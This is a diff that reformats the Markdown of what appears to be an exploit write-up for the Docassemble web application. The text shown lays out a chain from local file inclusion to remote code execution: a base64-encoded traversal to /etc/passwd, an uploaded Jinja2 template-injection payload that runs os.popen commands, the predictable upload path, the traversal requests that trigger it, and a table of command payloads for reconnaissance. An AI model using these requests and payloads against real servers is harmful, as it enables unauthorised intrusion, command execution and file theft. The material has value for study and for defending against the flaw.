@@ -25,6 +25,7 @@ Host: target.example.com
 ```
 
 Base64 `state` param (bypasses naive string filters):
+
 ```
 GET /interview?state=L2V0Yy9wYXNzd2Q= HTTP/1.1
 Host: target.example.com
@@ -49,18 +50,22 @@ Host: target.example.com
 ### Step 4: Escalate to RCE via File Upload + Traversal + Jinja2 SSTI
 
 1. Upload SSTI payload (`# use jinja` magic comment required for `update()` template rendering):
+
 ```
 # use jinja
 {{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
 ```
 
-2. Uploads stored at predictable path:
+1. Uploads stored at predictable path:
+
 ```
 /usr/share/docassemble/files/000/000/000/<hex-id>/file.<ext>
 ```
+
 Decimal upload ID visible in `/uploadedfile/<decimal-id>/` URL → convert to hex.
 
-3. Use traversal to force Jinja2 render:
+1. Use traversal to force Jinja2 render:
+
 ```
 GET /interview?i=/usr/share/docassemble/files/000/000/000/008/file.payload HTTP/1.1
 Host: target.example.com
@@ -69,12 +74,14 @@ Host: target.example.com
 ## Example Requests
 
 **LFI confirmation:**
+
 ```
 GET /interview?i=/etc/passwd HTTP/1.1
 # Server returns Docassemble error page with /etc/passwd contents in exception trace
 ```
 
 **SSTI trigger (post-upload):**
+
 ```
 GET /interview?i=/usr/share/docassemble/files/000/000/000/008/file.payload HTTP/1.1
 # Response: command output (uid=...) rendered inline in error page
@@ -83,7 +90,7 @@ GET /interview?i=/usr/share/docassemble/files/000/000/000/008/file.payload HTTP/
 ## SSTI Verification Payloads
 
 | Goal | Payload |
-|---|---|
+| --- | --- |
 | Confirm execution | `os.popen('id').read()` |
 | Hostname | `os.popen('hostname').read()` |
 | Network discovery | `os.popen('ip addr').read()` |
